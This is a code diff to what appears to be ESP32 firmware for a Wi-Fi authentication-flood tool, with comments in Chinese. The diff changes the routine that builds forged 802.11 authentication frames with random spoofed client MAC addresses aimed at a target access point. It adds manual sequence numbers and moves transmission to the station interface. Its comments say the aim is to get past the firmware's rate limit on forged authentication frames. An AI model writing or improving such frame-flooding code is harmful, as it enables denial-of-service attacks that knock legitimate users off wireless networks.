@@ -55,7 +55,7 @@ void mod_authflood_configure(const uint8_t bssid[6], uint8_t channel, uint8_t ba
     portEXIT_CRITICAL(&s_lock);
 }
 
-static void build_auth(uint8_t f[30], const uint8_t bssid[6], const uint8_t sa[6])
+static void build_auth(uint8_t f[30], const uint8_t bssid[6], const uint8_t sa[6], uint16_t seq)
 {
     memset(f, 0, 30);
     f[0] = 0xB0; /* management: authentication */
@@ -63,6 +63,9 @@ static void build_auth(uint8_t f[30], const uint8_t bssid[6], const uint8_t sa[6
     memcpy(&f[4], bssid, 6);  /* addr1 DA = AP */
     memcpy(&f[10], sa, 6);    /* addr2 SA = 随机客户端 MAC */
     memcpy(&f[16], bssid, 6); /* addr3 BSSID */
+    /* seq ctrl: fragment 0 | sequence(12bit) << 4（en_sys_seq=false 时由本帧自带） */
+    f[22] = (uint8_t)((seq << 4) & 0xff);
+    f[23] = (uint8_t)(seq >> 4);
     /* body: auth algorithm 0 (Open System), transaction seq 1, status 0 */
     f[24] = 0x00; f[25] = 0x00;
     f[26] = 0x01; f[27] = 0x00;
@@ -126,6 +129,7 @@ static void authflood_task(void *arg)
 
     uint8_t frame[30];
     uint8_t sa[6];
+    uint16_t seq = 0;
     const int64_t interval_us = (int64_t)interval * 1000LL;
     int64_t start_us = esp_timer_get_time();
     int64_t end_us = s_secs ? (start_us + (int64_t)s_secs * 1000000LL) : 0;
@@ -148,8 +152,14 @@ static void authflood_task(void *arg)
              * 限制与 SA 数量无关，因此恢复每帧独立随机 MAC。 */
             esp_fill_random(sa, 6);
             sa[0] = (uint8_t)((sa[0] & 0xfe) | 0x02);
-            build_auth(frame, s_bssid, sa);
-            err = esp_wifi_80211_tx(WIFI_IF_AP, frame, sizeof(frame), true);
+            build_auth(frame, s_bssid, sa, seq);
+            seq = (uint16_t)((seq + 1) & 0x0fff);
+            /*
+             * 实机 v0.11.x 用 WIFI_IF_AP + en_sys_seq=true 时，Auth 只有 ~47 帧就到 NO_MEM。
+             * 社区参考实现用 WIFI_IF_STA + 手动序号（en_sys_seq=false）发 Deauth/Auth；
+             * v0.12.1 试验：改用 STA 接口并由本帧自带序号，看能否绕开 AP 路径对伪造 SA Auth 的限流。
+             */
+            err = esp_wifi_80211_tx(WIFI_IF_STA, frame, sizeof(frame), false);
             if (err == ESP_OK) {
                 ok++;
                 round_ok++;
